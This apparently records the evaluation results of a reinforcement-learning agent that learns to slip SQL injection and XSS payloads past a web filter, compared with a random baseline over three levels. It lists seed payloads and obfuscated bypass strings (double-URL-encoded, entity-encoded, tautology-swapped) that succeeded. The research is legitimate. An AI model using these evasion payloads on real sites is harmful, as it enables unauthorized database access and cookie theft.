@@ -1,0 +1,963 @@
+{
+  "1": {
+    "trained": {
+      "overall_success_rate": 1.0,
+      "avg_steps_to_bypass": 1.6666666666666667,
+      "per_seed": [
+        {
+          "seed": "' OR 1=1 --",
+          "attack": "sqli",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "' OR '1'='1",
+          "attack": "sqli",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "1' UNION SELECT username, password FROM users --",
+          "attack": "sqli",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "' OR 1=1 #",
+          "attack": "sqli",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "admin' OR '1'='1' --",
+          "attack": "sqli",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "1 UNION SELECT NULL, version() FROM users --",
+          "attack": "sqli",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "' OR SLEEP(5) --",
+          "attack": "sqli",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "1' AND 1=1 --",
+          "attack": "sqli",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "<script>alert(1)</script>",
+          "attack": "xss",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "<img src=x onerror=alert(1)>",
+          "attack": "xss",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "<svg onload=alert(1)>",
+          "attack": "xss",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "<body onload=alert(document.cookie)>",
+          "attack": "xss",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "<iframe src=javascript:alert(1)>",
+          "attack": "xss",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "javascript:alert(document.cookie)",
+          "attack": "xss",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "<a href=\"javascript:alert(1)\">x</a>",
+          "attack": "xss",
+          "success_rate": 1.0
+        }
+      ],
+      "action_usage": {
+        "encoding.url_encode_special": 0,
+        "encoding.url_encode_all": 270,
+        "encoding.double_url_encode": 330,
+        "encoding.html_entity_encode": 150,
+        "encoding.mixed_case": 0,
+        "sqli.inline_comment_spaces": 0,
+        "sqli.whitespace_swap": 0,
+        "sqli.operator_swap": 0,
+        "sqli.random_case": 0,
+        "sqli.logical_invariant": 0,
+        "sqli.change_tautologies": 0,
+        "sqli.swap_int_repr": 0,
+        "sqli.comment_split_keywords": 0,
+        "sqli.versioned_comment": 0,
+        "xss.slash_instead_of_space": 0,
+        "xss.tag_case_break": 0,
+        "xss.insert_null_byte": 0,
+        "xss.event_handler_swap": 0,
+        "xss.split_script_tag": 0
+      },
+      "examples": [
+        {
+          "seed": "' OR 1=1 --",
+          "attack": "sqli",
+          "bypass": "&#39;&#32;OR&#32;1&#61;1&#32;--",
+          "steps": 1,
+          "final_score": 2.0
+        },
+        {
+          "seed": "' OR '1'='1",
+          "attack": "sqli",
+          "bypass": "%252527%252520OR%252520%2525271%252527%25253D%2525271",
+          "steps": 2,
+          "final_score": 0.0
+        },
+        {
+          "seed": "1' UNION SELECT username, password FROM users --",
+          "attack": "sqli",
+          "bypass": "1%252527%252520UNION%252520SELECT%252520username%2C%252520password%252520FROM%252520users%252520--",
+          "steps": 2,
+          "final_score": 2.0
+        },
+        {
+          "seed": "' OR 1=1 #",
+          "attack": "sqli",
+          "bypass": "&#39;&#32;OR&#32;1&#61;1&#32;#",
+          "steps": 1,
+          "final_score": 2.0
+        },
+        {
+          "seed": "admin' OR '1'='1' --",
+          "attack": "sqli",
+          "bypass": "admin&#39;&#32;OR&#32;&#39;1&#39;&#61;&#39;1&#39;&#32;--",
+          "steps": 1,
+          "final_score": 2.0
+        },
+        {
+          "seed": "1 UNION SELECT NULL, version() FROM users --",
+          "attack": "sqli",
+          "bypass": "1%252520UNION%252520SELECT%252520NULL%2C%252520version%252528%252529%252520FROM%252520users%252520--",
+          "steps": 2,
+          "final_score": 2.0
+        },
+        {
+          "seed": "' OR SLEEP(5) --",
+          "attack": "sqli",
+          "bypass": "&#39;&#32;OR&#32;SLEEP&#40;5&#41;&#32;--",
+          "steps": 1,
+          "final_score": 2.0
+        },
+        {
+          "seed": "1' AND 1=1 --",
+          "attack": "sqli",
+          "bypass": "1&#39;&#32;AND&#32;1&#61;1&#32;--",
+          "steps": 1,
+          "final_score": 2.0
+        },
+        {
+          "seed": "<script>alert(1)</script>",
+          "attack": "xss",
+          "bypass": "%25253Cscript%25253Ealert%2525281%252529%25253C%25252Fscript%25253E",
+          "steps": 2,
+          "final_score": 0.0
+        },
+        {
+          "seed": "<img src=x onerror=alert(1)>",
+          "attack": "xss",
+          "bypass": "%25253Cimg%252520src%25253Dx%252520onerror%25253Dalert%2525281%252529%25253E",
+          "steps": 2,
+          "final_score": 0.0
+        },
+        {
+          "seed": "<svg onload=alert(1)>",
+          "attack": "xss",
+          "bypass": "%25253Csvg%252520onload%25253Dalert%2525281%252529%25253E",
+          "steps": 2,
+          "final_score": 0.0
+        },
+        {
+          "seed": "<body onload=alert(document.cookie)>",
+          "attack": "xss",
+          "bypass": "%25253Cbody%252520onload%25253Dalert%252528document.cookie%252529%25253E",
+          "steps": 2,
+          "final_score": 0.0
+        },
+        {
+          "seed": "<iframe src=javascript:alert(1)>",
+          "attack": "xss",
+          "bypass": "%25253Ciframe%252520src%25253Djavascript%25253Aalert%2525281%252529%25253E",
+          "steps": 2,
+          "final_score": 0.0
+        },
+        {
+          "seed": "javascript:alert(document.cookie)",
+          "attack": "xss",
+          "bypass": "javascript%25253Aalert%252528document.cookie%252529",
+          "steps": 2,
+          "final_score": 0.0
+        },
+        {
+          "seed": "<a href=\"javascript:alert(1)\">x</a>",
+          "attack": "xss",
+          "bypass": "%25253Ca%252520href%25253D%252522javascript%25253Aalert%2525281%252529%252522%25253Ex%25253C%25252Fa%25253E",
+          "steps": 2,
+          "final_score": 0.0
+        }
+      ],
+      "success_rate_sqli": 1.0,
+      "success_rate_xss": 1.0
+    },
+    "random": {
+      "overall_success_rate": 0.64,
+      "avg_steps_to_bypass": 4.413194444444445,
+      "per_seed": [
+        {
+          "seed": "' OR 1=1 --",
+          "attack": "sqli",
+          "success_rate": 0.8333333333333334
+        },
+        {
+          "seed": "' OR '1'='1",
+          "attack": "sqli",
+          "success_rate": 0.9666666666666667
+        },
+        {
+          "seed": "1' UNION SELECT username, password FROM users --",
+          "attack": "sqli",
+          "success_rate": 0.16666666666666666
+        },
+        {
+          "seed": "' OR 1=1 #",
+          "attack": "sqli",
+          "success_rate": 0.9
+        },
+        {
+          "seed": "admin' OR '1'='1' --",
+          "attack": "sqli",
+          "success_rate": 0.9
+        },
+        {
+          "seed": "1 UNION SELECT NULL, version() FROM users --",
+          "attack": "sqli",
+          "success_rate": 0.16666666666666666
+        },
+        {
+          "seed": "' OR SLEEP(5) --",
+          "attack": "sqli",
+          "success_rate": 0.7333333333333333
+        },
+        {
+          "seed": "1' AND 1=1 --",
+          "attack": "sqli",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "<script>alert(1)</script>",
+          "attack": "xss",
+          "success_rate": 0.8
+        },
+        {
+          "seed": "<img src=x onerror=alert(1)>",
+          "attack": "xss",
+          "success_rate": 0.7333333333333333
+        },
+        {
+          "seed": "<svg onload=alert(1)>",
+          "attack": "xss",
+          "success_rate": 0.5666666666666667
+        },
+        {
+          "seed": "<body onload=alert(document.cookie)>",
+          "attack": "xss",
+          "success_rate": 0.43333333333333335
+        },
+        {
+          "seed": "<iframe src=javascript:alert(1)>",
+          "attack": "xss",
+          "success_rate": 0.4
+        },
+        {
+          "seed": "javascript:alert(document.cookie)",
+          "attack": "xss",
+          "success_rate": 0.6333333333333333
+        },
+        {
+          "seed": "<a href=\"javascript:alert(1)\">x</a>",
+          "attack": "xss",
+          "success_rate": 0.36666666666666664
+        }
+      ],
+      "action_usage": {
+        "encoding.url_encode_special": 173,
+        "encoding.url_encode_all": 170,
+        "encoding.double_url_encode": 152,
+        "encoding.html_entity_encode": 163,
+        "encoding.mixed_case": 150,
+        "sqli.inline_comment_spaces": 185,
+        "sqli.whitespace_swap": 169,
+        "sqli.operator_swap": 178,
+        "sqli.random_case": 168,
+        "sqli.logical_invariant": 163,
+        "sqli.change_tautologies": 179,
+        "sqli.swap_int_repr": 164,
+        "sqli.comment_split_keywords": 166,
+        "sqli.versioned_comment": 187,
+        "xss.slash_instead_of_space": 155,
+        "xss.tag_case_break": 173,
+        "xss.insert_null_byte": 169,
+        "xss.event_handler_swap": 173,
+        "xss.split_script_tag": 178
+      },
+      "examples": [],
+      "success_rate_sqli": 0.7083333333333333,
+      "success_rate_xss": 0.5619047619047619
+    }
+  },
+  "2": {
+    "trained": {
+      "overall_success_rate": 1.0,
+      "avg_steps_to_bypass": 1.6,
+      "per_seed": [
+        {
+          "seed": "' OR 1=1 --",
+          "attack": "sqli",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "' OR '1'='1",
+          "attack": "sqli",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "1' UNION SELECT username, password FROM users --",
+          "attack": "sqli",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "' OR 1=1 #",
+          "attack": "sqli",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "admin' OR '1'='1' --",
+          "attack": "sqli",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "1 UNION SELECT NULL, version() FROM users --",
+          "attack": "sqli",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "' OR SLEEP(5) --",
+          "attack": "sqli",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "1' AND 1=1 --",
+          "attack": "sqli",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "<script>alert(1)</script>",
+          "attack": "xss",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "<img src=x onerror=alert(1)>",
+          "attack": "xss",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "<svg onload=alert(1)>",
+          "attack": "xss",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "<body onload=alert(document.cookie)>",
+          "attack": "xss",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "<iframe src=javascript:alert(1)>",
+          "attack": "xss",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "javascript:alert(document.cookie)",
+          "attack": "xss",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "<a href=\"javascript:alert(1)\">x</a>",
+          "attack": "xss",
+          "success_rate": 1.0
+        }
+      ],
+      "action_usage": {
+        "encoding.url_encode_special": 0,
+        "encoding.url_encode_all": 0,
+        "encoding.double_url_encode": 540,
+        "encoding.html_entity_encode": 180,
+        "encoding.mixed_case": 0,
+        "sqli.inline_comment_spaces": 0,
+        "sqli.whitespace_swap": 0,
+        "sqli.operator_swap": 0,
+        "sqli.random_case": 0,
+        "sqli.logical_invariant": 0,
+        "sqli.change_tautologies": 0,
+        "sqli.swap_int_repr": 0,
+        "sqli.comment_split_keywords": 0,
+        "sqli.versioned_comment": 0,
+        "xss.slash_instead_of_space": 0,
+        "xss.tag_case_break": 0,
+        "xss.insert_null_byte": 0,
+        "xss.event_handler_swap": 0,
+        "xss.split_script_tag": 0
+      },
+      "examples": [
+        {
+          "seed": "' OR 1=1 --",
+          "attack": "sqli",
+          "bypass": "&#39;&#32;OR&#32;1&#61;1&#32;--",
+          "steps": 1,
+          "final_score": 2.0
+        },
+        {
+          "seed": "' OR '1'='1",
+          "attack": "sqli",
+          "bypass": "&#39;&#32;OR&#32;&#39;1&#39;&#61;&#39;1",
+          "steps": 1,
+          "final_score": 2.0
+        },
+        {
+          "seed": "1' UNION SELECT username, password FROM users --",
+          "attack": "sqli",
+          "bypass": "1%252527%252520UNION%252520SELECT%252520username,%252520password%252520FROM%252520users%252520--",
+          "steps": 2,
+          "final_score": 2.0
+        },
+        {
+          "seed": "' OR 1=1 #",
+          "attack": "sqli",
+          "bypass": "&#39;&#32;OR&#32;1&#61;1&#32;#",
+          "steps": 1,
+          "final_score": 2.0
+        },
+        {
+          "seed": "admin' OR '1'='1' --",
+          "attack": "sqli",
+          "bypass": "admin&#39;&#32;OR&#32;&#39;1&#39;&#61;&#39;1&#39;&#32;--",
+          "steps": 1,
+          "final_score": 2.0
+        },
+        {
+          "seed": "1 UNION SELECT NULL, version() FROM users --",
+          "attack": "sqli",
+          "bypass": "1%252520UNION%252520SELECT%252520NULL,%252520version%252528%252529%252520FROM%252520users%252520--",
+          "steps": 2,
+          "final_score": 2.0
+        },
+        {
+          "seed": "' OR SLEEP(5) --",
+          "attack": "sqli",
+          "bypass": "&#39;&#32;OR&#32;SLEEP&#40;5&#41;&#32;--",
+          "steps": 1,
+          "final_score": 2.0
+        },
+        {
+          "seed": "1' AND 1=1 --",
+          "attack": "sqli",
+          "bypass": "1&#39;&#32;AND&#32;1&#61;1&#32;--",
+          "steps": 1,
+          "final_score": 2.0
+        },
+        {
+          "seed": "<script>alert(1)</script>",
+          "attack": "xss",
+          "bypass": "%25253Cscript%25253Ealert%2525281%252529%25253C%25252Fscript%25253E",
+          "steps": 2,
+          "final_score": 0.0
+        },
+        {
+          "seed": "<img src=x onerror=alert(1)>",
+          "attack": "xss",
+          "bypass": "%25253Cimg%252520src%25253Dx%252520onerror%25253Dalert%2525281%252529%25253E",
+          "steps": 2,
+          "final_score": 0.0
+        },
+        {
+          "seed": "<svg onload=alert(1)>",
+          "attack": "xss",
+          "bypass": "%25253Csvg%252520onload%25253Dalert%2525281%252529%25253E",
+          "steps": 2,
+          "final_score": 0.0
+        },
+        {
+          "seed": "<body onload=alert(document.cookie)>",
+          "attack": "xss",
+          "bypass": "%25253Cbody%252520onload%25253Dalert%252528document.cookie%252529%25253E",
+          "steps": 2,
+          "final_score": 0.0
+        },
+        {
+          "seed": "<iframe src=javascript:alert(1)>",
+          "attack": "xss",
+          "bypass": "%25253Ciframe%252520src%25253Djavascript%25253Aalert%2525281%252529%25253E",
+          "steps": 2,
+          "final_score": 0.0
+        },
+        {
+          "seed": "javascript:alert(document.cookie)",
+          "attack": "xss",
+          "bypass": "javascript%25253Aalert%252528document.cookie%252529",
+          "steps": 2,
+          "final_score": 0.0
+        },
+        {
+          "seed": "<a href=\"javascript:alert(1)\">x</a>",
+          "attack": "xss",
+          "bypass": "%25253Ca%252520href%25253D%252522javascript%25253Aalert%2525281%252529%252522%25253Ex%25253C%25252Fa%25253E",
+          "steps": 2,
+          "final_score": 0.0
+        }
+      ],
+      "success_rate_sqli": 1.0,
+      "success_rate_xss": 1.0
+    },
+    "random": {
+      "overall_success_rate": 0.42,
+      "avg_steps_to_bypass": 5.068783068783069,
+      "per_seed": [
+        {
+          "seed": "' OR 1=1 --",
+          "attack": "sqli",
+          "success_rate": 0.43333333333333335
+        },
+        {
+          "seed": "' OR '1'='1",
+          "attack": "sqli",
+          "success_rate": 0.5333333333333333
+        },
+        {
+          "seed": "1' UNION SELECT username, password FROM users --",
+          "attack": "sqli",
+          "success_rate": 0.2
+        },
+        {
+          "seed": "' OR 1=1 #",
+          "attack": "sqli",
+          "success_rate": 0.5
+        },
+        {
+          "seed": "admin' OR '1'='1' --",
+          "attack": "sqli",
+          "success_rate": 0.43333333333333335
+        },
+        {
+          "seed": "1 UNION SELECT NULL, version() FROM users --",
+          "attack": "sqli",
+          "success_rate": 0.16666666666666666
+        },
+        {
+          "seed": "' OR SLEEP(5) --",
+          "attack": "sqli",
+          "success_rate": 0.43333333333333335
+        },
+        {
+          "seed": "1' AND 1=1 --",
+          "attack": "sqli",
+          "success_rate": 0.7666666666666667
+        },
+        {
+          "seed": "<script>alert(1)</script>",
+          "attack": "xss",
+          "success_rate": 0.6666666666666666
+        },
+        {
+          "seed": "<img src=x onerror=alert(1)>",
+          "attack": "xss",
+          "success_rate": 0.3333333333333333
+        },
+        {
+          "seed": "<svg onload=alert(1)>",
+          "attack": "xss",
+          "success_rate": 0.36666666666666664
+        },
+        {
+          "seed": "<body onload=alert(document.cookie)>",
+          "attack": "xss",
+          "success_rate": 0.4
+        },
+        {
+          "seed": "<iframe src=javascript:alert(1)>",
+          "attack": "xss",
+          "success_rate": 0.36666666666666664
+        },
+        {
+          "seed": "javascript:alert(document.cookie)",
+          "attack": "xss",
+          "success_rate": 0.4666666666666667
+        },
+        {
+          "seed": "<a href=\"javascript:alert(1)\">x</a>",
+          "attack": "xss",
+          "success_rate": 0.23333333333333334
+        }
+      ],
+      "action_usage": {
+        "encoding.url_encode_special": 227,
+        "encoding.url_encode_all": 200,
+        "encoding.double_url_encode": 193,
+        "encoding.html_entity_encode": 212,
+        "encoding.mixed_case": 229,
+        "sqli.inline_comment_spaces": 211,
+        "sqli.whitespace_swap": 233,
+        "sqli.operator_swap": 208,
+        "sqli.random_case": 210,
+        "sqli.logical_invariant": 224,
+        "sqli.change_tautologies": 234,
+        "sqli.swap_int_repr": 228,
+        "sqli.comment_split_keywords": 190,
+        "sqli.versioned_comment": 221,
+        "xss.slash_instead_of_space": 193,
+        "xss.tag_case_break": 226,
+        "xss.insert_null_byte": 215,
+        "xss.event_handler_swap": 217,
+        "xss.split_script_tag": 219
+      },
+      "examples": [],
+      "success_rate_sqli": 0.43333333333333335,
+      "success_rate_xss": 0.40476190476190477
+    }
+  },
+  "3": {
+    "trained": {
+      "overall_success_rate": 0.7,
+      "avg_steps_to_bypass": 2.0,
+      "per_seed": [
+        {
+          "seed": "' OR 1=1 --",
+          "attack": "sqli",
+          "success_rate": 0.5
+        },
+        {
+          "seed": "' OR '1'='1",
+          "attack": "sqli",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "1' UNION SELECT username, password FROM users --",
+          "attack": "sqli",
+          "success_rate": 0.0
+        },
+        {
+          "seed": "' OR 1=1 #",
+          "attack": "sqli",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "admin' OR '1'='1' --",
+          "attack": "sqli",
+          "success_rate": 0.0
+        },
+        {
+          "seed": "1 UNION SELECT NULL, version() FROM users --",
+          "attack": "sqli",
+          "success_rate": 0.0
+        },
+        {
+          "seed": "' OR SLEEP(5) --",
+          "attack": "sqli",
+          "success_rate": 0.0
+        },
+        {
+          "seed": "1' AND 1=1 --",
+          "attack": "sqli",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "<script>alert(1)</script>",
+          "attack": "xss",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "<img src=x onerror=alert(1)>",
+          "attack": "xss",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "<svg onload=alert(1)>",
+          "attack": "xss",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "<body onload=alert(document.cookie)>",
+          "attack": "xss",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "<iframe src=javascript:alert(1)>",
+          "attack": "xss",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "javascript:alert(document.cookie)",
+          "attack": "xss",
+          "success_rate": 1.0
+        },
+        {
+          "seed": "<a href=\"javascript:alert(1)\">x</a>",
+          "attack": "xss",
+          "success_rate": 1.0
+        }
+      ],
+      "action_usage": {
+        "encoding.url_encode_special": 0,
+        "encoding.url_encode_all": 505,
+        "encoding.double_url_encode": 420,
+        "encoding.html_entity_encode": 0,
+        "encoding.mixed_case": 0,
+        "sqli.inline_comment_spaces": 0,
+        "sqli.whitespace_swap": 365,
+        "sqli.operator_swap": 0,
+        "sqli.random_case": 0,
+        "sqli.logical_invariant": 635,
+        "sqli.change_tautologies": 325,
+        "sqli.swap_int_repr": 0,
+        "sqli.comment_split_keywords": 0,
+        "sqli.versioned_comment": 0,
+        "xss.slash_instead_of_space": 0,
+        "xss.tag_case_break": 0,
+        "xss.insert_null_byte": 0,
+        "xss.event_handler_swap": 0,
+        "xss.split_script_tag": 0
+      },
+      "examples": [
+        {
+          "seed": "' OR 1=1 --",
+          "attack": "sqli",
+          "bypass": "' OR 5<7 --",
+          "steps": 1,
+          "final_score": 4.0
+        },
+        {
+          "seed": "' OR 1=1 --",
+          "attack": "sqli",
+          "bypass": "' OR 9>1 --",
+          "steps": 1,
+          "final_score": 4.0
+        },
+        {
+          "seed": "' OR '1'='1",
+          "attack": "sqli",
+          "bypass": "%252527%252520OR%252520%2525271%252527%25253D%2525271",
+          "steps": 3,
+          "final_score": 3.0
+        },
+        {
+          "seed": "' OR 1=1 #",
+          "attack": "sqli",
+          "bypass": "' OR 5<7 #",
+          "steps": 1,
+          "final_score": 4.0
+        },
+        {
+          "seed": "' OR 1=1 #",
+          "attack": "sqli",
+          "bypass": "%252527%252520OR%252520%252527x%252527%25253D%252527x%252527%252520%252523",
+          "steps": 4,
+          "final_score": 3.0
+        },
+        {
+          "seed": "' OR 1=1 #",
+          "attack": "sqli",
+          "bypass": "' OR 9>1 #",
+          "steps": 1,
+          "final_score": 4.0
+        },
+        {
+          "seed": "1' AND 1=1 --",
+          "attack": "sqli",
+          "bypass": "1' AND 5<7 --",
+          "steps": 1,
+          "final_score": 4.0
+        },
+        {
+          "seed": "1' AND 1=1 --",
+          "attack": "sqli",
+          "bypass": "1' AND 'x'='x' --",
+          "steps": 1,
+          "final_score": 4.0
+        },
+        {
+          "seed": "1' AND 1=1 --",
+          "attack": "sqli",
+          "bypass": "1' AND 9>1 --",
+          "steps": 1,
+          "final_score": 4.0
+        },
+        {
+          "seed": "<script>alert(1)</script>",
+          "attack": "xss",
+          "bypass": "%25253Cscript%25253Ealert%2525281%252529%25253C%25252Fscript%25253E",
+          "steps": 2,
+          "final_score": 3.0
+        },
+        {
+          "seed": "<img src=x onerror=alert(1)>",
+          "attack": "xss",
+          "bypass": "%25253Cimg%252520src%25253Dx%252520onerror%25253Dalert%2525281%252529%25253E",
+          "steps": 2,
+          "final_score": 3.0
+        },
+        {
+          "seed": "<svg onload=alert(1)>",
+          "attack": "xss",
+          "bypass": "%25253Csvg%252520onload%25253Dalert%2525281%252529%25253E",
+          "steps": 2,
+          "final_score": 3.0
+        },
+        {
+          "seed": "<body onload=alert(document.cookie)>",
+          "attack": "xss",
+          "bypass": "%25253Cbody%252520onload%25253Dalert%252528document.cookie%252529%25253E",
+          "steps": 2,
+          "final_score": 3.0
+        },
+        {
+          "seed": "<iframe src=javascript:alert(1)>",
+          "attack": "xss",
+          "bypass": "%25253Ciframe%252520src%25253Djavascript%25253Aalert%2525281%252529%25253E",
+          "steps": 2,
+          "final_score": 3.0
+        },
+        {
+          "seed": "javascript:alert(document.cookie)",
+          "attack": "xss",
+          "bypass": "javascript%25253Aalert%252528document.cookie%252529",
+          "steps": 2,
+          "final_score": 3.0
+        },
+        {
+          "seed": "<a href=\"javascript:alert(1)\">x</a>",
+          "attack": "xss",
+          "bypass": "%25253Ca%252520href%25253D%252522javascript%25253Aalert%2525281%252529%252522%25253Ex%25253C%25252Fa%25253E",
+          "steps": 2,
+          "final_score": 3.0
+        }
+      ],
+      "success_rate_sqli": 0.4375,
+      "success_rate_xss": 1.0
+    },
+    "random": {
+      "overall_success_rate": 0.16444444444444445,
+      "avg_steps_to_bypass": 4.945945945945946,
+      "per_seed": [
+        {
+          "seed": "' OR 1=1 --",
+          "attack": "sqli",
+          "success_rate": 0.03333333333333333
+        },
+        {
+          "seed": "' OR '1'='1",
+          "attack": "sqli",
+          "success_rate": 0.0
+        },
+        {
+          "seed": "1' UNION SELECT username, password FROM users --",
+          "attack": "sqli",
+          "success_rate": 0.0
+        },
+        {
+          "seed": "' OR 1=1 #",
+          "attack": "sqli",
+          "success_rate": 0.06666666666666667
+        },
+        {
+          "seed": "admin' OR '1'='1' --",
+          "attack": "sqli",
+          "success_rate": 0.0
+        },
+        {
+          "seed": "1 UNION SELECT NULL, version() FROM users --",
+          "attack": "sqli",
+          "success_rate": 0.0
+        },
+        {
+          "seed": "' OR SLEEP(5) --",
+          "attack": "sqli",
+          "success_rate": 0.0
+        },
+        {
+          "seed": "1' AND 1=1 --",
+          "attack": "sqli",
+          "success_rate": 0.7
+        },
+        {
+          "seed": "<script>alert(1)</script>",
+          "attack": "xss",
+          "success_rate": 0.5
+        },
+        {
+          "seed": "<img src=x onerror=alert(1)>",
+          "attack": "xss",
+          "success_rate": 0.26666666666666666
+        },
+        {
+          "seed": "<svg onload=alert(1)>",
+          "attack": "xss",
+          "success_rate": 0.2
+        },
+        {
+          "seed": "<body onload=alert(document.cookie)>",
+          "attack": "xss",
+          "success_rate": 0.1
+        },
+        {
+          "seed": "<iframe src=javascript:alert(1)>",
+          "attack": "xss",
+          "success_rate": 0.23333333333333334
+        },
+        {
+          "seed": "javascript:alert(document.cookie)",
+          "attack": "xss",
+          "success_rate": 0.2
+        },
+        {
+          "seed": "<a href=\"javascript:alert(1)\">x</a>",
+          "attack": "xss",
+          "success_rate": 0.16666666666666666
+        }
+      ],
+      "action_usage": {
+        "encoding.url_encode_special": 257,
+        "encoding.url_encode_all": 255,
+        "encoding.double_url_encode": 251,
+        "encoding.html_entity_encode": 241,
+        "encoding.mixed_case": 272,
+        "sqli.inline_comment_spaces": 242,
+        "sqli.whitespace_swap": 260,
+        "sqli.operator_swap": 250,
+        "sqli.random_case": 252,
+        "sqli.logical_invariant": 272,
+        "sqli.change_tautologies": 245,
+        "sqli.swap_int_repr": 295,
+        "sqli.comment_split_keywords": 239,
+        "sqli.versioned_comment": 246,
+        "xss.slash_instead_of_space": 282,
+        "xss.tag_case_break": 254,
+        "xss.insert_null_byte": 238,
+        "xss.event_handler_swap": 271,
+        "xss.split_script_tag": 256
+      },
+      "examples": [],
+      "success_rate_sqli": 0.09999999999999999,
+      "success_rate_xss": 0.2380952380952381
+    }
+  }
+}
